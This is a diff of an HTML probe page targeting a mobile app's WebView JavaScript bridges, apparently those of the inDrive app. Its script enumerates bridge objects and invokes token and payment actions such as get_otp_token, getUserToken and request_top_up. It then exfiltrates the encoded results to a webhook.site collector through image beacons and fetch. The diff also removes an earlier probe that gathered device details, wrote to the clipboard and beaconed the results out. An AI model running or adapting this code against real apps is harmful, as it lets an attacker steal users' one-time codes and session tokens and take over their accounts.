@@ -1,16 +1,38 @@
 <!doctype html><html><head><meta name="viewport" content="width=device-width"></head>
-<body style="font:15px monospace;padding:10px"><h3>sample bridge probe</h3><pre id="o">running</pre>
+<body style="font:15px monospace;padding:10px"><h3>sample webview probe</h3><pre id="o">running</pre>
 <script>
-var out=[];var TAG='226930';
-function R(tag){try{var q=btoa(unescape(encodeURIComponent(out.join(' | ')))).replace(/\+/g,'-').replace(/\//g,'_').replace(/=+$/,'');new Image().src='https://webhook.site/64281016-49aa-4700-865d-44559acaaa94/r?tag='+TAG+'-'+tag+'&d='+q;fetch('https://webhook.site/64281016-49aa-4700-865d-44559acaaa94/f?tag='+TAG+'-'+tag,{mode:'no-cors'});}catch(e){}}
-function L(s){out.push(s);try{document.getElementById('o').textContent=out.join('\n');}catch(e){}}
-L('href='+location.href);L('Android='+typeof window.Android);L('inDrive='+typeof window.inDrive);
-if(window.Android){var ks=[];for(var k in window.Android){ks.push(k);}L('keys='+ks.join(','));}
-R('t1');
-try{L('ver='+window.Android.getAppVersion());}catch(e){L('verERR='+e);}
-try{L('model='+window.Android.getDeviceModel());}catch(e){L('modelERR='+e);}
-try{L('os='+window.Android.getOsVersion());}catch(e){L('osERR='+e);}
-R('t2');
-try{window.Android.copyToClipboard('sample-clip-dummy');L('clip=ok');}catch(e){L('clipERR='+e);}
-R('t3');
+var out=[];var TAG='227020';
+var WH='https://webhook.site/64281016-49aa-4700-865d-44559acaaa94';
+function R(tag){try{var q=btoa(unescape(encodeURIComponent(out.join(' | ')))).replace(/\+/g,'-').replace(/\//g,'_').replace(/=+$/,'');new Image().src=WH+'/r?tag='+TAG+'-'+tag+'&d='+q;fetch(WH+'/f?tag='+TAG+'-'+tag,{mode:'no-cors'});}catch(e){}}
+function L(s){out.push(String(s).slice(0,300));try{document.getElementById('o').textContent=out.join('\n');}catch(e){}}
+function keysOf(o){var ks=[];try{for(var k in o){ks.push(k+':'+typeof o[k]);}}catch(e){}return ks.join(',');}
+R('boot');
+L('href='+location.href);
+// enumerate candidate bridges
+var cands=['Android','inDrive','indrive','inDriveBridge','IndriveJsBridge','NativeBridge','webkit','JsBridge','bridge','AndroidBridge','InDrive'];
+for(var i=0;i<cands.length;i++){var c=cands[i];try{L(c+'='+typeof window[c]);}catch(e){}}
+try{if(window.webkit&&window.webkit.messageHandlers){L('wk='+keysOf(window.webkit.messageHandlers));}}catch(e){}
+if(window.Android){L('Akeys='+keysOf(window.Android));}
+if(window.inDrive){L('Ikeys='+keysOf(window.inDrive));}
+R('t1');out=[];
+// try sensitive actions via postMessage-style bridge on both objects
+var acts=['get_otp_token','get_acdc','account_added_success','request_top_up','payment_status','open_browser_tab','getUserToken','getToken','auth_token','get_access_token','openDeepLink','navigate','share','closeDialog','close','getUser','get_user','app_info','getDeviceInfo'];
+var objs={};
+if(window.Android)objs.Android=window.Android;
+if(window.inDrive)objs.inDrive=window.inDrive;
+for(var on in objs){var o=objs[on];
+  for(var j=0;j<acts.length;j++){var a=acts[j];
+    var payloads=[JSON.stringify({action:a,type:a,name:a}),JSON.stringify({type:'action',action:a}),a];
+    for(var p=0;p<payloads.length;p++){
+      try{var r=(typeof o.postMessage==='function')?o.postMessage(payloads[p]):'noPM';L(on+'.PM '+a+'/'+p+' => '+String(r).slice(0,160));}
+      catch(e){L(on+'.PMERR '+a+'/'+p+' '+e);}
+    }
+    try{if(typeof o[a]==='function'){var rr=o[a]('{}');L(on+'.'+a+'() => '+String(rr).slice(0,160));}}catch(e){L(on+'.'+a+'ERR '+e);}
+  }
+}
+R('t2');out=[];
+// generic window.postMessage (in case the page-side bridge listens for message events)
+try{window.postMessage(JSON.stringify({action:'get_otp_token'}),'*');L('wpm=ok');}catch(e){L('wpmERR='+e);}
+try{window.postMessage('get_otp_token','*');L('wpm2=ok');}catch(e){L('wpm2ERR='+e);}
+setTimeout(function(){R('t3');},4000);
 </script></body></html>
